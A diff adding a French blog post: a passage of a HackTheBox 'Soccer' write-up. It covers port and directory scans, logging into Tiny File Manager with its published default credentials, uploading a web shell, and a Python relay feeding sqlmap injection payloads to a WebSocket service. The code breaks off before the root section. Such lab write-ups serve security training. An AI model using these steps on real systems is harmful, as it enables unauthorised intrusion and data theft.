@@ -1,0 +1,504 @@
+<!DOCTYPE html>
+<html lang="fr-FR">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, minimum-scale=1.0" />
+<meta name="author" content="6r3g">
+<meta name="description" content="Clean and simple blog">
+<meta name="keywords" content="htb, soccer, tiny, doas, sqlmap, websocket">
+<title>HTB - Soccer | BLOG.6R3G.FR</title>
+<link rel="preload" href="/fonts/ibm-plex-mono-latin-400-normal.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="/css/main.min.90a2fbb3a1e868c2a3b4f7c3209b7f66575418c52679083333b12a1d0c164bc9.css" integrity="sha256-kKL7s6HoaMKjtPfDIJt/ZldUGMUmeQgzM7EqHQwWS8k=">
+
+<style type="text/css" media="screen">
+  @media (prefers-color-scheme: dark) { 
+    /* Sober, high-contrast syntax colours for RFCish.
+   Text stays black (or light grey in dark mode); keywords are bold,
+   comments italic. A few muted colours separate strings, numbers and names.
+   Every colour keeps a contrast ratio of at least 4.5:1 on the page background. */
+/* PreWrapper */ .chroma { color: var(--fg); background-color: transparent; }
+/* Error: the lexer is often wrong on config files, do not highlight */ .chroma .err { color: inherit; background: none; }
+/* LineHighlight */ .chroma .hl { background-color: #333333; }
+/* LineNumbers */ .chroma .lnt, .chroma .ln { white-space: pre; user-select: none; margin-right: 0.4em; padding: 0 0.4em; color: #a8a8a8; }
+/* LineTable */ .chroma .lntable, .chroma .lntd { border-spacing: 0; padding: 0; margin: 0; border: 0; vertical-align: top; }
+/* Line links */ .chroma .lnlinks { outline: none; text-decoration: none; color: inherit; }
+/* Keywords */ .chroma .k, .chroma .kc, .chroma .kd, .chroma .kn, .chroma .kp, .chroma .kr, .chroma .kt { color: #ffffff; font-weight: 700; }
+/* Comments */ .chroma .c, .chroma .ch, .chroma .cm, .chroma .c1, .chroma .cs, .chroma .cp, .chroma .cpf { color: #a8a8a8; font-style: italic; }
+/* Strings */ .chroma .s, .chroma .sa, .chroma .sb, .chroma .sc, .chroma .dl, .chroma .sd, .chroma .s2, .chroma .se, .chroma .sh, .chroma .si, .chroma .sx, .chroma .sr, .chroma .s1, .chroma .ss { color: #8fd19e; }
+/* Numbers and literals */ .chroma .m, .chroma .mb, .chroma .mf, .chroma .mh, .chroma .mi, .chroma .il, .chroma .mo, .chroma .l, .chroma .ld { color: #f2b46d; }
+/* Functions, classes, builtins, tags */ .chroma .nf, .chroma .fm, .chroma .nc, .chroma .nb, .chroma .bp, .chroma .nt, .chroma .nd, .chroma .ne, .chroma .nn { color: #c9aefc; }
+/* Attributes, properties, variables */ .chroma .na, .chroma .py, .chroma .nv, .chroma .vc, .chroma .vg, .chroma .vi, .chroma .no { color: #e8c886; }
+/* Diff */ .chroma .gd { color: #ff8f86; } .chroma .gi { color: #8fd19e; }
+/* Generic */ .chroma .ge { font-style: italic; } .chroma .gs { font-weight: 700; } .chroma .gh, .chroma .gu { font-weight: 700; } .chroma .gp { color: #a8a8a8; user-select: none; }
+
+  }
+  @media (prefers-color-scheme: light) { 
+    /* Sober, high-contrast syntax colours for RFCish.
+   Text stays black (or light grey in dark mode); keywords are bold,
+   comments italic. A few muted colours separate strings, numbers and names.
+   Every colour keeps a contrast ratio of at least 4.5:1 on the page background. */
+/* PreWrapper */ .chroma { color: var(--fg); background-color: transparent; }
+/* Error: the lexer is often wrong on config files, do not highlight */ .chroma .err { color: inherit; background: none; }
+/* LineHighlight */ .chroma .hl { background-color: #e3e3e3; }
+/* LineNumbers */ .chroma .lnt, .chroma .ln { white-space: pre; user-select: none; margin-right: 0.4em; padding: 0 0.4em; color: #595959; }
+/* LineTable */ .chroma .lntable, .chroma .lntd { border-spacing: 0; padding: 0; margin: 0; border: 0; vertical-align: top; }
+/* Line links */ .chroma .lnlinks { outline: none; text-decoration: none; color: inherit; }
+/* Keywords */ .chroma .k, .chroma .kc, .chroma .kd, .chroma .kn, .chroma .kp, .chroma .kr, .chroma .kt { color: #000000; font-weight: 700; }
+/* Comments */ .chroma .c, .chroma .ch, .chroma .cm, .chroma .c1, .chroma .cs, .chroma .cp, .chroma .cpf { color: #595959; font-style: italic; }
+/* Strings */ .chroma .s, .chroma .sa, .chroma .sb, .chroma .sc, .chroma .dl, .chroma .sd, .chroma .s2, .chroma .se, .chroma .sh, .chroma .si, .chroma .sx, .chroma .sr, .chroma .s1, .chroma .ss { color: #0b5a1e; }
+/* Numbers and literals */ .chroma .m, .chroma .mb, .chroma .mf, .chroma .mh, .chroma .mi, .chroma .il, .chroma .mo, .chroma .l, .chroma .ld { color: #8a3a00; }
+/* Functions, classes, builtins, tags */ .chroma .nf, .chroma .fm, .chroma .nc, .chroma .nb, .chroma .bp, .chroma .nt, .chroma .nd, .chroma .ne, .chroma .nn { color: #5b2a86; }
+/* Attributes, properties, variables */ .chroma .na, .chroma .py, .chroma .nv, .chroma .vc, .chroma .vg, .chroma .vi, .chroma .no { color: #6b4a00; }
+/* Diff */ .chroma .gd { color: #a30000; } .chroma .gi { color: #0b5a1e; }
+/* Generic */ .chroma .ge { font-style: italic; } .chroma .gs { font-weight: 700; } .chroma .gh, .chroma .gu { font-weight: 700; } .chroma .gp { color: #595959; user-select: none; }
+ 
+  }
+</style>
+<style>
+   
+  :root { --label-figure: "Figure"; --label-colon: " :"; }
+</style>
+<link rel="icon" href="/img/favicon.ico" type="image/x-icon" />
+</head>
+<body>
+<header>
+<div>
+	<a class="title" href="/">BLOG.6R3G.FR</a>
+  </div>
+  <div>
+  
+  
+  <nav>
+  <input type="checkbox" id="menu-toggle" class="menu-toggle">
+  <label for="menu-toggle" class="hamburger" aria-label="Menu">☰</label>
+  <ul class="nav-links"><li><a class="menu" href="/">BLOG</a></li><li><a class="menu" href="https://notes.6r3g.fr/">NOTES</a></li></ul>
+</nav>
+
+</div>
+</header>
+<main><article>
+    <section class="rfc-front">
+	<div class="rfc-header">
+		<div>
+			<div>Statut : PUBLIÉ</div>
+			<div>Aussi en : Null</div>
+			<div>Catégorie : <a href="/categories/write-up/">Write-Up</a></div>
+		</div>
+		<div class="right">
+			<div>6r3g</div>
+			<div>juin 2023</div>
+			<div>Série : <a href="/series/hackthebox/">HackTheBox</a></div>
+		</div>
+	</div>
+
+	<h1 class="rfc-title">HTB - Soccer</h1>
+<ul class="tags post-tags">
+  <li><a href="/tags/htb/">#htb</a></li>
+  <li><a href="/tags/soccer/">#soccer</a></li>
+  <li><a href="/tags/tiny/">#tiny</a></li>
+  <li><a href="/tags/doas/">#doas</a></li>
+  <li><a href="/tags/sqlmap/">#sqlmap</a></li>
+  <li><a href="/tags/websocket/">#websocket</a></li>
+</ul>
+	<h2 class="nocount" id="status">Statut de ce document</h2>
+	<p>Ce document est une note personnelle publiée à titre informatif. Il ne constitue pas une norme.
+	</p>
+	<h2 class="nocount" id="copyright">Droits d’auteur</h2>
+	<p>6r3g © 2026</p>
+	<h2 class="nocount" id="toc">Table des matières</h2>
+<nav class="toc" aria-label="Table des matières">
+<a class="l2" href="#reconnaissance"><span class="t">1.  Reconnaissance</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l2" href="#application-de-management"><span class="t">2.  Application de management</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l2" href="#web-shell"><span class="t">3.  web shell</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l2" href="#soc-playersoccerhtb"><span class="t">4.  soc-player.soccer.htb</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l2" href="#root"><span class="t">5.  ROOT</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+</nav>
+</section>
+
+<section class="content">
+	<h1 id="abstract">Abstract<a class="pil" href="#abstract" aria-label="Lien vers cette section">§</a></h1><p>Une box easy bien sympathique à étages, il fallait dans un premier temps énumérer pour accéder à une interface d&rsquo;administration utilisant des identifiants par défaut. Ensuite découvrir une autre appli web vulnérable à une sqli mais  via un websocket. Pour le flag root, une elevation de privilèges grâce <code>doas</code> (l&rsquo;alter ego de <code>sudo</code> sur BSD) et le détournement d&rsquo;une fonctionnalité de <code>dstat</code>.</p>
+<h2 id="reconnaissance">Reconnaissance<a class="pil" href="#reconnaissance" aria-label="Lien vers cette section">§</a></h2><p>Comme d&rsquo;habitude, on commence par scanner l&rsquo;ip fournie et inspecter les services exposés.</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">nmap</span> <span class="l">-p-</span> <span class="l">--min-rate</span> 10000 10.10.11.194
+</span></span><span class="line"><span class="cl"><span class="nf">Starting</span> Nmap 7.80 <span class="o">(</span> <span class="nf">https://nmap.org</span> <span class="o">)</span> at 2023-02-24 15:00 CET
+</span></span><span class="line"><span class="cl"><span class="nf">Nmap</span> scan report for 10.10.11.194
+</span></span><span class="line"><span class="cl"><span class="nf">Host</span> is up <span class="o">(</span><span class="nf">0.049s</span> latency<span class="o">)</span>.
+</span></span><span class="line"><span class="cl"><span class="nf">Not</span> shown: 65532 closed ports
+</span></span><span class="line"><span class="cl"><span class="nf">PORT</span>     STATE SERVICE
+</span></span><span class="line"><span class="cl"><span class="nf">22/tcp</span>   open  ssh
+</span></span><span class="line"><span class="cl"><span class="nf">80/tcp</span>   open  http
+</span></span><span class="line"><span class="cl"><span class="nf">9091/tcp</span> open  xmltec-xmlmail
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nf">Nmap</span> done: 1 IP address <span class="o">(</span><span class="nf">1</span> host up<span class="o">)</span> scanned in 6.83 seconds
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">nmap</span> <span class="l">-sCV</span> <span class="l">-p</span> 22,80,9091 10.10.11.194
+</span></span><span class="line"><span class="cl"><span class="nf">Starting</span> Nmap 7.80 <span class="o">(</span> <span class="nf">https://nmap.org</span> <span class="o">)</span> at 2023-02-24 15:00 CET
+</span></span><span class="line"><span class="cl"><span class="nf">Nmap</span> scan report for 10.10.11.194
+</span></span><span class="line"><span class="cl"><span class="nf">Host</span> is up <span class="o">(</span><span class="nf">0.035s</span> latency<span class="o">)</span>.
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nf">PORT</span>     STATE SERVICE         VERSION
+</span></span><span class="line"><span class="cl"><span class="nf">22/tcp</span>   open  ssh             OpenSSH 8.2p1 Ubuntu 4ubuntu0.5 <span class="o">(</span><span class="nf">Ubuntu</span> Linux<span class="o">;</span> <span class="nf">protocol</span> 2.0<span class="o">)</span>
+</span></span><span class="line"><span class="cl"><span class="nf">80/tcp</span>   open  http            nginx 1.18.0 <span class="o">(</span><span class="nf">Ubuntu</span><span class="o">)</span>
+</span></span><span class="line"><span class="cl"><span class="o">|</span><span class="nf">_http-server-header:</span> nginx/1.18.0 <span class="o">(</span><span class="nf">Ubuntu</span><span class="o">)</span>
+</span></span><span class="line"><span class="cl"><span class="o">|</span><span class="nf">_http-title:</span> Did not follow redirect to http://soccer.htb/
+</span></span><span class="line"><span class="cl"><span class="nf">9091/tcp</span> open  xmltec-xmlmail?
+</span></span><span class="line"><span class="cl"><span class="o">|</span> <span class="nf">fingerprint-strings:</span>
+</span></span><span class="line"><span class="cl"><span class="o">|</span>   <span class="nf">DNSStatusRequestTCP,</span> DNSVersionBindReqTCP, Help, RPCCheck, SSLSessionReq, drda, informix:
+</span></span><span class="line"><span class="cl"><span class="o">|</span>     <span class="nf">HTTP/1.1</span> 400 Bad Request
+</span></span><span class="line"><span class="cl"><span class="o">|</span>     <span class="nf">Connection:</span> close
+</span></span><span class="line"><span class="cl"><span class="nf">...</span>
+</span></span></code></pre></div><p>Donc on est sur une box Linux, avec du <code>ssh</code>, du <code>http</code> avec comme vhost <code>soccer.htb</code> (sans surprise) et un service pour l&rsquo;instant inconnu sur le port <code>9091</code>.</p>
+<figure class="photo" id="fig-0">
+<a class="zoom-in" href="#zoom-0" aria-label="Agrandir l’image"><img src="/img/HTB-Soccer-1_hu_10a9187b8066505.webp" alt="" width="440" height="109" loading="lazy" decoding="async"></a>
+</figure>
+<div class="zoom photo" id="zoom-0" role="dialog" aria-label="">
+<a class="zoom-close" href="#fig-0"><span>[fermer]</span></a>
+<img src="/img/HTB-Soccer-1.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-Soccer-1.png">Ouvrir le fichier original</a>
+</div><p>Le site principal est une vitrine, je navigue rapidement dedans mais rien d&rsquo;intérressant à priori dans la source des différentes pages.</p>
+<h2 id="application-de-management">Application de management<a class="pil" href="#application-de-management" aria-label="Lien vers cette section">§</a></h2><p>On énumère un peu avec GoBuster pour trouver un dossier &ldquo;caché&rdquo;, je m&rsquo;arrête sur <code>tiny</code></p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">gobuster</span> dir <span class="l">-w</span> <span class="o">`</span><span class="nf">fzf-wordlists</span><span class="o">`</span> <span class="l">-u</span> http://soccer.htb/
+</span></span><span class="line"><span class="cl"><span class="nf">===============================================================</span>
+</span></span><span class="line"><span class="cl"><span class="nf">Gobuster</span> v3.3
+</span></span><span class="line"><span class="cl"><span class="nf">by</span> OJ Reeves <span class="o">(</span><span class="nf">@TheColonial</span><span class="o">)</span> <span class="o">&amp;</span> <span class="nf">Christian</span> Mehlmauer <span class="o">(</span><span class="nf">@firefart</span><span class="o">)</span>
+</span></span><span class="line"><span class="cl"><span class="nf">===============================================================</span>
+</span></span><span class="line"><span class="cl"><span class="nf">[+]</span> Url:                     http://soccer.htb/
+</span></span><span class="line"><span class="cl"><span class="nf">[+]</span> Method:                  GET
+</span></span><span class="line"><span class="cl"><span class="nf">[+]</span> Threads:                 10
+</span></span><span class="line"><span class="cl"><span class="nf">[+]</span> Wordlist:                /usr/share/seclists/Discovery/Web-Content/directory-list-2.3-medium.txt
+</span></span><span class="line"><span class="cl"><span class="nf">[+]</span> Negative Status codes:   404
+</span></span><span class="line"><span class="cl"><span class="nf">[+]</span> User Agent:              gobuster/3.3
+</span></span><span class="line"><span class="cl"><span class="nf">[+]</span> Timeout:                 10s
+</span></span><span class="line"><span class="cl"><span class="nf">===============================================================</span>
+</span></span><span class="line"><span class="cl"><span class="nf">2023/02/24</span> 15:09:18 Starting gobuster in directory enumeration mode
+</span></span><span class="line"><span class="cl"><span class="nf">===============================================================</span>
+</span></span><span class="line"><span class="cl"><span class="nf">/tiny</span>                 <span class="o">(</span><span class="nf">Status:</span> 301<span class="o">)</span> [Size: 178] [--<span class="o">&gt;</span> http://soccer.htb/tiny/]
+</span></span><span class="line"><span class="cl"><span class="nf">Progress:</span> 19365 / 220561 <span class="o">(</span><span class="nf">8.78%</span><span class="o">)</span>^C
+</span></span></code></pre></div><p>On regarde un peu, l&rsquo;interface est protégé par une page d&rsquo;authentification.</p>
+<figure class="photo" id="fig-1">
+<a class="zoom-in" href="#zoom-1" aria-label="Agrandir l’image"><img src="/img/HTB-Soccer-2_hu_8be0f5f3de6ae8b7.webp" alt="" width="510" height="568" loading="lazy" decoding="async"></a>
+</figure>
+<div class="zoom photo" id="zoom-1" role="dialog" aria-label="">
+<a class="zoom-close" href="#fig-1"><span>[fermer]</span></a>
+<img src="/img/HTB-Soccer-2.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-Soccer-2.png">Ouvrir le fichier original</a>
+</div><p>En inspectant la source de la page on obtient le produit et la version. Il s&rsquo;agit d&rsquo;un gestionnaire de fichiers en PHP dans sa version 2.4.3 .
+<a href="https://tinyfilemanager.github.io/" target="_blank" rel="noopener">https://tinyfilemanager.github.io/</a></p>
+<figure class="photo" id="fig-2">
+<a class="zoom-in" href="#zoom-2" aria-label="Agrandir l’image"><img src="/img/HTB-Soccer-3_hu_e7f4cce045002797.webp" alt="" width="1175" height="113" loading="lazy" decoding="async"></a>
+</figure>
+<div class="zoom photo" id="zoom-2" role="dialog" aria-label="">
+<a class="zoom-close" href="#fig-2"><span>[fermer]</span></a>
+<img src="/img/HTB-Soccer-3.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-Soccer-3.png">Ouvrir le fichier original</a>
+</div><p>Ces informations comptent car nous permettent d&rsquo;aller faire un petit tour sur github  pour rechercher les &ldquo;fix&rdquo; sur les releases suivantes . La version qui lui succède, la 2.4.7 , contient des correctifs de sécurité.</p>
+<figure class="photo" id="fig-3">
+<a class="zoom-in" href="#zoom-3" aria-label="Agrandir l’image"><img src="/img/HTB-Soccer-4_hu_155b883821f49701.webp" alt="" width="960" height="268" loading="lazy" decoding="async"></a>
+</figure>
+<div class="zoom photo" id="zoom-3" role="dialog" aria-label="">
+<a class="zoom-close" href="#fig-3"><span>[fermer]</span></a>
+<img src="/img/HTB-Soccer-4.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-Soccer-4.png">Ouvrir le fichier original</a>
+</div><p>Donc deux fix sur cette version</p>
+<figure class="photo" id="fig-4">
+<a class="zoom-in" href="#zoom-4" aria-label="Agrandir l’image"><img src="/img/HTB-Soccer-5_hu_1759a96e261e3bc3.webp" alt="" width="598" height="135" loading="lazy" decoding="async"></a>
+</figure>
+<div class="zoom photo" id="zoom-4" role="dialog" aria-label="">
+<a class="zoom-close" href="#fig-4"><span>[fermer]</span></a>
+<img src="/img/HTB-Soccer-5.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-Soccer-5.png">Ouvrir le fichier original</a>
+</div><p>l&rsquo;issue 525 pour une XSS &hellip;osef, mais  la 527 concerne une SSRF &hellip; un peu plus intéressante, je m&rsquo;attarde dessus. Cette vulnérabilité permet d&rsquo;uploader un image qui se trouverait sur le localhost, permettant de lire la cible, mais pour ça il faut déjà accéder à l&rsquo;interface en tant qu&rsquo;utilisateur&hellip;</p>
+<p>Sur la page du projet sur github on trouve les utilisateurs par défaut :</p>
+<blockquote>
+<p>Default username/password: <strong>admin/admin@123</strong> and <strong>user/12345</strong>.</p>
+
+</blockquote><p>le user fonctionne et l&rsquo;admin aussi.</p>
+<p>donc la SSRF ne sert à rien pour le moment&hellip;bizarre</p>
+<aside class="note note-note" role="note">
+<p class="note-label"><strong><strong>Guess &hellip;</strong></strong></p>
+<p>EDIT : en fait avec la SSRF on devait pouvoir requêter sur http://127.0.0.1:3000 et gauler le site caché <a href="http://soc-player.soccer.htb" target="_blank" rel="noopener">http://soc-player.soccer.htb</a> mais je vois pas comment guess le port 3000 puisque ça on le découvre via le webshell et un <code>netstat -ntaupe</code> à la rigeur&hellip;</p>
+</aside><h2 id="web-shell">web shell<a class="pil" href="#web-shell" aria-label="Lien vers cette section">§</a></h2><p>Je ne suis pas sûr que ce soit la voie attendue, mais j&rsquo;upload d&rsquo;un webshell via le compte admin pour reconnaissance.
+Il s&rsquo;avère qu&rsquo;on ne pas pas uploader directement dans <strong>uploads</strong> mais en revanche on peut créer un dossier dedans et uploader dans ce sous-dossier. Donc je crée un dossier <code>x</code> et  go upload wso.php</p>
+<p>Une fois que j&rsquo;ai un shell j&rsquo;upload <a href="https://github.com/carlospolop/PEASS-ng/tree/master/linPEAS" target="_blank" rel="noopener">linpeas.sh</a> pour une reconnaissance rapide et exhaustive.</p>
+<p>Je finis par trouver dans la conf nginx un second site : <strong>soc-player.soccer.htb</strong></p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">cat</span> /etc/nginx/sites-enabled/soc-player.htb
+</span></span><span class="line"><span class="cl"><span class="nf">server</span> {
+</span></span><span class="line"><span class="cl">	<span class="nf">listen</span> 80<span class="o">;</span>
+</span></span><span class="line"><span class="cl">	<span class="nf">listen</span> [::]:80<span class="o">;</span>
+</span></span><span class="line"><span class="cl">	<span class="nf">server_name</span> soc-player.soccer.htb<span class="o">;</span>
+</span></span><span class="line"><span class="cl">	<span class="nf">root</span> /root/app/views<span class="o">;</span>
+</span></span><span class="line"><span class="cl">	<span class="nf">location</span> / {
+</span></span><span class="line"><span class="cl">		<span class="nf">proxy_pass</span> http://localhost:3000<span class="o">;</span>
+</span></span><span class="line"><span class="cl">		<span class="nf">proxy_http_version</span> 1.1<span class="o">;</span>
+</span></span><span class="line"><span class="cl">		<span class="nf">proxy_set_header</span> Upgrade <span class="nv">$http_upgrade</span><span class="o">;</span>
+</span></span><span class="line"><span class="cl">		<span class="nf">proxy_set_header</span> Connection <span class="s1">&#39;upgrade&#39;</span><span class="o">;</span>
+</span></span><span class="line"><span class="cl">		<span class="nf">proxy_set_header</span> Host <span class="nv">$host</span><span class="o">;</span>
+</span></span><span class="line"><span class="cl">		<span class="nf">proxy_cache_bypass</span> <span class="nv">$http_upgrade</span><span class="o">;</span>
+</span></span><span class="line"><span class="cl">	<span class="k">}</span>
+</span></span><span class="line"><span class="cl"><span class="k">}</span>
+</span></span></code></pre></div><h2 id="soc-playersoccerhtb">soc-player.soccer.htb<a class="pil" href="#soc-playersoccerhtb" aria-label="Lien vers cette section">§</a></h2><figure class="photo" id="fig-5">
+<a class="zoom-in" href="#zoom-5" aria-label="Agrandir l’image"><img src="/img/HTB-Soccer-6_hu_ada5539da0ed0267.webp" alt="" width="650" height="106" loading="lazy" decoding="async"></a>
+</figure>
+<div class="zoom photo" id="zoom-5" role="dialog" aria-label="">
+<a class="zoom-close" href="#fig-5"><span>[fermer]</span></a>
+<img src="/img/HTB-Soccer-6.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-Soccer-6.png">Ouvrir le fichier original</a>
+</div><p>Ce site a plus de fonctionnalités, on peut se connecter, voir les matchs et reserver un ticket.
+c&rsquo;est là que sert le port 9091 vu au scan, à voir comment ça marche et qu&rsquo;est ce qui catch les requêtes sur ce port.
+On ne peut pas accéder au code pour l&rsquo;instant, puisque dans <em>/root/app/view</em></p>
+<figure class="photo" id="fig-6">
+<a class="zoom-in" href="#zoom-6" aria-label="Agrandir l’image"><img src="/img/HTB-Soccer-7_hu_47009ba8f3b8d77a.webp" alt="" width="1440" height="553" loading="lazy" decoding="async"></a>
+</figure>
+<div class="zoom photo" id="zoom-6" role="dialog" aria-label="">
+<a class="zoom-close" href="#fig-6"><span>[fermer]</span></a>
+<img src="/img/HTB-Soccer-7.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-Soccer-7.png">Ouvrir le fichier original</a>
+</div><p>On a du websocket sur le port 9091 qui vérifie la validité du ticket de foot attribué.</p>
+<figure class="photo" id="fig-7">
+<a class="zoom-in" href="#zoom-7" aria-label="Agrandir l’image"><img src="/img/HTB-Soccer-8_hu_8a7ad4e02bd00457.webp" alt="" width="621" height="169" loading="lazy" decoding="async"></a>
+</figure>
+<div class="zoom photo" id="zoom-7" role="dialog" aria-label="">
+<a class="zoom-close" href="#fig-7"><span>[fermer]</span></a>
+<img src="/img/HTB-Soccer-8.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-Soccer-8.png">Ouvrir le fichier original</a>
+</div><figure class="photo" id="fig-8">
+<a class="zoom-in" href="#zoom-8" aria-label="Agrandir l’image"><img src="/img/HTB-Soccer-9_hu_b3433236b3ba85e7.webp" alt="" width="624" height="141" loading="lazy" decoding="async"></a>
+</figure>
+<div class="zoom photo" id="zoom-8" role="dialog" aria-label="">
+<a class="zoom-close" href="#fig-8"><span>[fermer]</span></a>
+<img src="/img/HTB-Soccer-9.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-Soccer-9.png">Ouvrir le fichier original</a>
+</div><p>je creuse la piste sqli sur <code>id</code>.
+Après quelques recherches on tombe sur un article qui parle de cette problématique :  <a href="https://rayhan0x01.github.io/ctf/2021/04/02/blind-sqli-over-websocket-automation.html" target="_blank" rel="noopener">https://rayhan0x01.github.io/ctf/2021/04/02/blind-sqli-over-websocket-automation.html</a> . Le truc serait de pouvoir faire un sqlmap via le websocket&hellip; intérressant.</p>
+<p>Donc il faut monter un serveur web qui ferait proxy et passerait les tests sqlmap en entrée sur le websocket proxyfié en backend.</p>
+<p>code du PoC adapté au contexte :</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-python" data-lang="python"><span class="line"><span class="cl"><span class="kn">from</span> <span class="nn">http.server</span> <span class="kn">import</span> <span class="n">SimpleHTTPRequestHandler</span>
+</span></span><span class="line"><span class="cl"><span class="kn">from</span> <span class="nn">socketserver</span> <span class="kn">import</span> <span class="n">TCPServer</span>
+</span></span><span class="line"><span class="cl"><span class="kn">from</span> <span class="nn">urllib.parse</span> <span class="kn">import</span> <span class="n">unquote</span><span class="p">,</span> <span class="n">urlparse</span>
+</span></span><span class="line"><span class="cl"><span class="kn">from</span> <span class="nn">websocket</span> <span class="kn">import</span> <span class="n">create_connection</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="n">ws_server</span> <span class="o">=</span> <span class="s2">&#34;ws://soc-player.soccer.htb:9091/&#34;</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="k">def</span> <span class="nf">send_ws</span><span class="p">(</span><span class="n">payload</span><span class="p">):</span>
+</span></span><span class="line"><span class="cl">	<span class="n">ws</span> <span class="o">=</span> <span class="n">create_connection</span><span class="p">(</span><span class="n">ws_server</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">	<span class="c1"># If the server returns a response on connect, use below line	</span>
+</span></span><span class="line"><span class="cl">	<span class="c1"># resp = ws.recv() # If server returns something like a token on connect </span>
+</span></span><span class="line"><span class="cl">	<span class="c1"># you can find and extract from here</span>
+</span></span><span class="line"><span class="cl">	
+</span></span><span class="line"><span class="cl">	<span class="c1"># For our case, format the payload in JSON</span>
+</span></span><span class="line"><span class="cl">	<span class="c1"># replacing &#34; with &#39; to avoid breaking JSON structure</span>
+</span></span><span class="line"><span class="cl">	<span class="n">message</span> <span class="o">=</span> <span class="n">unquote</span><span class="p">(</span><span class="n">payload</span><span class="p">)</span><span class="o">.</span><span class="n">replace</span><span class="p">(</span><span class="s1">&#39;&#34;&#39;</span><span class="p">,</span><span class="s1">&#39;</span><span class="se">\&#39;</span><span class="s1">&#39;</span><span class="p">)</span> 
+</span></span><span class="line"><span class="cl">	<span class="n">data</span> <span class="o">=</span> <span class="s1">&#39;{&#34;id&#34;:&#34;</span><span class="si">%s</span><span class="s1">&#34;}&#39;</span> <span class="o">%</span> <span class="n">message</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">	<span class="n">ws</span><span class="o">.</span><span class="n">send</span><span class="p">(</span><span class="n">data</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">	<span class="n">resp</span> <span class="o">=</span> <span class="n">ws</span><span class="o">.</span><span class="n">recv</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">	<span class="n">ws</span><span class="o">.</span><span class="n">close</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">	<span class="k">if</span> <span class="n">resp</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">		<span class="k">return</span> <span class="n">resp</span>
+</span></span><span class="line"><span class="cl">	<span class="k">else</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">		<span class="k">return</span> <span class="s1">&#39;&#39;</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="k">def</span> <span class="nf">middleware_server</span><span class="p">(</span><span class="n">host_port</span><span class="p">,</span><span class="n">content_type</span><span class="o">=</span><span class="s2">&#34;text/plain&#34;</span><span class="p">):</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">	<span class="k">class</span> <span class="nc">CustomHandler</span><span class="p">(</span><span class="n">SimpleHTTPRequestHandler</span><span class="p">):</span>
+</span></span><span class="line"><span class="cl">		<span class="k">def</span> <span class="nf">do_GET</span><span class="p">(</span><span class="bp">self</span><span class="p">)</span> <span class="o">-&gt;</span> <span class="kc">None</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">			<span class="bp">self</span><span class="o">.</span><span class="n">send_response</span><span class="p">(</span><span class="mi">200</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">			<span class="k">try</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">				<span class="n">payload</span> <span class="o">=</span> <span class="n">urlparse</span><span class="p">(</span><span class="bp">self</span><span class="o">.</span><span class="n">path</span><span class="p">)</span><span class="o">.</span><span class="n">query</span><span class="o">.</span><span class="n">split</span><span class="p">(</span><span class="s1">&#39;=&#39;</span><span class="p">,</span><span class="mi">1</span><span class="p">)[</span><span class="mi">1</span><span class="p">]</span>
+</span></span><span class="line"><span class="cl">			<span class="k">except</span> <span class="ne">IndexError</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">				<span class="n">payload</span> <span class="o">=</span> <span class="kc">False</span>
+</span></span><span class="line"><span class="cl">				
+</span></span><span class="line"><span class="cl">			<span class="k">if</span> <span class="n">payload</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">				<span class="n">content</span> <span class="o">=</span> <span class="n">send_ws</span><span class="p">(</span><span class="n">payload</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">			<span class="k">else</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">				<span class="n">content</span> <span class="o">=</span> <span class="s1">&#39;No parameters specified!&#39;</span>
+</span></span><span class="line"><span class="cl">
